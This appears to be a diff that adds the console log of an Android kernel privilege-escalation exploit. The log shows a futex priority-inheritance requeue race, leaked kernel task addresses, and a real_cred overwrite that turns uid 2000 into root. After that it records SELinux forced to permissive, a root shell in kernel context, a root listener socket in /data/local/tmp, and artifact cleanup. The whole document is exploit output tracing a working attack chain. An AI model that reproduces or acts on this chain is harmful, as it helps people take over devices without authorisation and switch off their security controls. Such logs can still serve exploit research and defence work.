+[*] perf task: 0xffffff80657bb400 (44/1024 votes, 957 candidates near init_task discarded)
+[*] perf task: 0xffffff80657bb400 (62/1024 votes, 940 candidates near init_task discarded)
+[*] perf task: 0xffffff80657bb400 (105/1024 votes, 889 candidates near init_task discarded)
+[*] perf task: 0xffffff80657bb400 (62/1024 votes, 912 candidates near init_task discarded)
+[-] owner pool: dropped 4 duplicate task(s)
+[*] owner pool: 3 tasks
+[*]   owner[0]=0xffffff80657bb400
+[*]   owner[1]=0xffffff80240d5a00
+[*]   owner[2]=0xffffff8039d73600
+[*] owner thread tid=25596 cpu=1
+[*] waiter thread tid=25595 cpu=0
+[*] consumer thread tid=25597 cpu=0 (target=0)
+[*] main requeue target waiter_tid=25595 self=5556 cpu=1
+[*] waiter futex armed tid=25595 cpu=1 wait_sec=1
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[+]   [ckpt] enforce=0 -- write LANDED before the join
+[*] waiter futex done tid=25595 cpu=1 ret=-1 errno=11 sigusr1=4
+[*] mcast route enter walk#4 self=25595 cpu=1 waiter_tid=25595 page=ffffff8008498000 lock=ffffff8008498330 task=ffffff80657bb400 target=ffffff8036301990 value=ffffff8002b7cab8 off=96 attempts=1 probe=0 restamp=50000
+[*] mcast shape=A tri=0 pc=ffffff8036301988 right=ffffff8002b7cab8 left=0000000000000000 lock=ffffff8008498330 task=ffffff80657bb400
+[*] mcast route seq=1 walk#4 lock=ffffff8008498330 prev_ret=0 prev_errno=0 calls=0 success=0 restamps=0 self=25595 cpu=1
+[*] consumer FIRE seq=1 tid=25595 self=25597 cpu=0 calls_this=0
+[*] consumer seq=1 setattr done tid=25595 nice=1 ret=0 errno=0 self=25597 cpu=0 stamp_ret=-1 stamp_errno=99
+[*] mcast route won seq=1 walk#4 lock=ffffff8008498330
+[*] mcast route done=1 calls=1 success=1 step=0 errno=0 restamps=239
+[*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=1
+[*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+[*] waited 14500ms for the cred pair (cred/real_cred now match)
+[+] payload creds normalised to uid=0 gid=0
+[*] [T+39660ms]   PI route done
+[-]   self uid=2000 euid=2000 (post-route)
+[+] real_cred store verified: child real_cred uid 2000 -> 0
+[+] real_cred store verified: child real_cred uid 2000 -> 0
+[-] second shot (fresh page) routed=1 (verified=1)
+[+] W2 witness: beacon lead_uid=0 -- child_task really is uid 0 (independent of the route)
+[*] purge: 1 artifact(s) from an earlier run removed
+[-] restore agent: payload artefacts appeared -- restoring SELinux
+gl: no live root channel in /data/local/tmp -- the payload listener is not running (reboot, SIGKILL, or a chain that never completed)
+gl: removed 2 stale artifact(s); re-run the exploit to get a working su
+[*] file channel: fds ready (req=4 out=5 state=6 live=7) in /data/local/tmp
+[*] file channel: listener forked pid=25621
+[GLROOT] payload: doors open
+[GLROOT] shell up
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+enforce=Permissive
+srw-rw-rw- 1 root root 0 2026-10-26 17:51 /data/local/tmp/glroot.sock
+[-] ORACLE child exit: exited=1 code=0 signalled=0 sig=0
+[-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+[-] SELinux restore through root FAILED (enforce=1 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
